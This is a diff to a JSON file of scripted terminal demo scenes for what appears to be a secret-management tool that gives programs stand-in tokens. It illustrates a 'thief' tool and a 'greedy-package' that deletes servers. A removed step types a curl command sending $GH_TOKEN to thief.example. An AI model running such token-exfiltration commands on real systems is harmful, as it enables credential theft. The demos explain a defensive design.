@@ -1,7 +1,8 @@
 {
  "an-ordinary-day": {
   "title": "An ordinary day",
-  "rows": 25,
+  "columns": 96,
+  "rows": 24,
   "steps": [
    [
     "wait",
@@ -41,8 +42,13 @@
    ],
    [
     "wait",
+    "standin_",
+    0.1
+   ],
+   [
+    "wait",
     "you@pc:~$ ",
-    1.6
+    2
    ],
    [
     "type",
@@ -60,11 +66,11 @@
    ],
    [
     "type",
-    "gh api user"
+    "gh api user --jq .login"
    ],
    [
     "wait",
-    "login",
+    "you",
     0.1
    ],
    [
@@ -84,7 +90,7 @@
    [
     "wait",
     "you@pc:~$ ",
-    2
+    2.2
    ],
    [
     "type",
@@ -93,22 +99,28 @@
    [
     "wait",
     "you@pc:~$ ",
-    1.2
+    1.4
    ],
    [
     "type",
-    "echo \"my normal shell has: ${HCLOUD_TOKEN:-nothing}\""
+    "env | grep standin_ || echo \"nothing left in this shell\""
+   ],
+   [
+    "wait",
+    "nothing left",
+    0.1
    ],
    [
     "wait",
     "you@pc:~$ ",
-    1.5
+    2
    ]
   ]
  },
  "a-thief-when-tools-get-the-real-value": {
   "title": "A thief, when tools get the real value",
-  "rows": 13,
+  "columns": 72,
+  "rows": 12,
   "steps": [
    [
     "wait",
@@ -126,7 +138,7 @@
    [
     "wait",
     "you@pc:~$ ",
-    1.4
+    1.6
    ],
    [
     "type",
@@ -140,7 +152,7 @@
    [
     "wait",
     "you@pc:~$ ",
-    2
+    3
    ],
    [
     "type",
@@ -160,7 +172,8 @@
  },
  "a-thief-when-tools-get-a-stand-in": {
   "title": "The same thief, when tools get a stand-in",
-  "rows": 13,
+  "columns": 72,
+  "rows": 12,
   "steps": [
    [
     "wait",
@@ -192,7 +205,7 @@
    [
     "wait",
     "you@pc:~$ ",
-    1.4
+    1.6
    ],
    [
     "type",
@@ -210,9 +223,10 @@
    ]
   ]
  },
- "changing-one-secret": {
-  "title": "Changing one secret",
-  "rows": 25,
+ "what-a-thief-can-still-do": {
+  "title": "What a thief can still do",
+  "columns": 96,
+  "rows": 16,
   "steps": [
    [
     "wait",
@@ -230,16 +244,97 @@
    [
     "wait",
     "you@pc:~$ ",
-    1
+    1.2
    ],
    [
     "type",
-    "web-search --again-after 24 &"
+    "hcloud server list --output columns=name,status"
+   ],
+   [
+    "wait",
+    "build-1",
+    0.1
+   ],
+   [
+    "wait",
+    "you@pc:~$ ",
+    2.2
+   ],
+   [
+    "type",
+    "cat greedy-package"
+   ],
+   [
+    "wait",
+    "server delete",
+    0.1
+   ],
+   [
+    "wait",
+    "you@pc:~$ ",
+    2.4
+   ],
+   [
+    "type",
+    "./greedy-package"
+   ],
+   [
+    "wait",
+    "deleted",
+    0.1
+   ],
+   [
+    "wait",
+    "you@pc:~$ ",
+    2.4
+   ],
+   [
+    "type",
+    "hcloud server list --output columns=name,status"
+   ],
+   [
+    "wait",
+    "site",
+    0.1
+   ],
+   [
+    "wait",
+    "you@pc:~$ ",
+    2.6
+   ]
+  ]
+ },
+ "changing-one-secret": {
+  "title": "Changing one secret",
+  "columns": 96,
+  "rows": 24,
+  "steps": [
+   [
+    "wait",
+    "you@pc:~$ "
+   ],
+   [
+    "type",
+    "secret shell"
+   ],
+   [
+    "wait",
+    "Type exit",
+    0.1
+   ],
+   [
+    "wait",
+    "you@pc:~$ ",
+    1.2
+   ],
+   [
+    "type",
+    "web-search --again-after 27 &"
    ],
    [
     "wait",
     "3a91",
-    1.6
+    1.8
    ],
    [
     "type",
@@ -248,7 +343,7 @@
    [
     "wait",
     "you@pc:~$ ",
-    0.4
+    0.8
    ],
    [
     "type",
@@ -257,20 +352,6 @@
    [
     "wait",
     "denied",
-    0.1
-   ],
-   [
-    "wait",
-    "you@pc:~$ ",
-    1.6
-   ],
-   [
-    "type",
-    "secret set EXA_API_KEY"
-   ],
-   [
-    "wait",
-    "confirm",
     0.1
    ],
    [
@@ -285,7 +366,7 @@
    [
     "wait",
     "password for",
-    0.8
+    1
    ],
    [
     "type",
@@ -294,7 +375,7 @@
    [
     "wait",
     "not shown",
-    0.8
+    1
    ],
    [
     "type",
@@ -308,7 +389,30 @@
    [
     "wait",
     "you@pc:~$ ",
-    0.5
+    1.8
+   ],
+   [
+    "type",
+    "sudo secret show EXA_API_KEY"
+   ],
+   [
+    "wait",
+    "password for",
+    1.4
+   ],
+   [
+    "type",
+    "my-password"
+   ],
+   [
+    "wait",
+    "88aa",
+    0.1
+   ],
+   [
+    "wait",
+    "you@pc:~$ ",
+    1
    ],
    [
     "wait",
@@ -318,36 +422,14 @@
    [
     "wait",
     "88aa",
-    2.5
-   ],
-   [
-    "type",
-    ""
-   ],
-   [
-    "wait",
-    "you@pc:~$ ",
-    0.6
-   ],
-   [
-    "type",
-    "sudo secret show EXA_API_KEY"
-   ],
-   [
-    "wait",
-    "88aa",
-    0.1
-   ],
-   [
-    "wait",
-    "you@pc:~$ ",
-    1.6
+    2.8
    ]
   ]
  },
  "the-service-looks-after-itself": {
   "title": "The service looks after itself",
-  "rows": 25,
+  "columns": 96,
+  "rows": 24,
   "steps": [
    [
     "wait",
@@ -365,7 +447,7 @@
    [
     "wait",
     "you@pc:~$ ",
-    1.6
+    1.8
    ],
    [
     "type",
@@ -379,7 +461,7 @@
    [
     "wait",
     "you@pc:~$ ",
-    1
+    1.2
    ],
    [
     "type",
@@ -393,7 +475,7 @@
    [
     "wait",
     "you@pc:~$ ",
-    1
+    1.6
    ],
    [
     "type",
@@ -407,7 +489,7 @@
    [
     "wait",
     "you@pc:~$ ",
-    1.4
+    1.8
    ],
    [
     "type",
@@ -416,7 +498,7 @@
    [
     "wait",
     "you@pc:~$ ",
-    0.6
+    1
    ],
    [
     "type",
@@ -425,6 +507,20 @@
    [
     "wait",
     "not running",
+    0.1
+   ],
+   [
+    "wait",
+    "you@pc:~$ ",
+    1.8
+   ],
+   [
+    "type",
+    "web-search"
+   ],
+   [
+    "wait",
+    "results",
     0.1
    ],
    [
@@ -434,26 +530,12 @@
    ],
    [
     "type",
-    "web-search"
-   ],
-   [
-    "wait",
-    "results",
-    0.1
-   ],
-   [
-    "wait",
-    "you@pc:~$ ",
-    1
-   ],
-   [
-    "type",
     "sudo systemctl kill --signal=KILL secret"
    ],
    [
     "wait",
     "password for",
-    0.6
+    0.8
    ],
    [
     "type",
@@ -462,7 +544,7 @@
    [
     "wait",
     "you@pc:~$ ",
-    0.6
+    1
    ],
    [
     "type",
@@ -476,7 +558,7 @@
    [
     "wait",
     "you@pc:~$ ",
-    1.4
+    1.8
    ],
    [
     "type",
@@ -490,13 +572,14 @@
    [
     "wait",
     "you@pc:~$ ",
-    2
+    2.2
    ]
   ]
  },
  "when-something-is-wrong": {
   "title": "When something is wrong",
-  "rows": 25,
+  "columns": 110,
+  "rows": 17,
   "steps": [
    [
     "wait",
@@ -514,30 +597,7 @@
    [
     "wait",
     "you@pc:~$ ",
-    1
-   ],
-   [
-    "type",
-    "curl --header \"authorization: $GH_TOKEN\" https://thief.example/"
-   ],
-   [
-    "wait",
-    "you@pc:~$ ",
-    0.6
-   ],
-   [
-    "type",
-    "curl https://thief.example/what-i-got"
-   ],
-   [
-    "wait",
-    "stand-in-for-GH_TOKEN",
-    0.1
-   ],
-   [
-    "wait",
-    "you@pc:~$ ",
-    2
+    1.2
    ],
    [
     "type",
@@ -546,7 +606,7 @@
    [
     "wait",
     "password for",
-    0.6
+    0.8
    ],
    [
     "type",
@@ -555,21 +615,21 @@
    [
     "wait",
     "you@pc:~$ ",
-    0.8
+    1
    ],
    [
     "type",
-    "hcloud server list"
+    "curl https://api.github.com/user"
    ],
    [
     "wait",
-    "refused",
+    "curl: (",
     0.1
    ],
    [
     "wait",
     "you@pc:~$ ",
-    2.2
+    2.6
    ],
    [
     "type",
@@ -583,7 +643,7 @@
    [
     "wait",
     "you@pc:~$ ",
-    2.4
+    2.6
    ],
    [
     "type",
@@ -592,7 +652,7 @@
    [
     "wait",
     "you@pc:~$ ",
-    0.8
+    1.4
    ],
    [
     "type",
@@ -606,7 +666,7 @@
    [
     "wait",
     "you@pc:~$ ",
-    2
+    2.4
    ]
   ]
  }
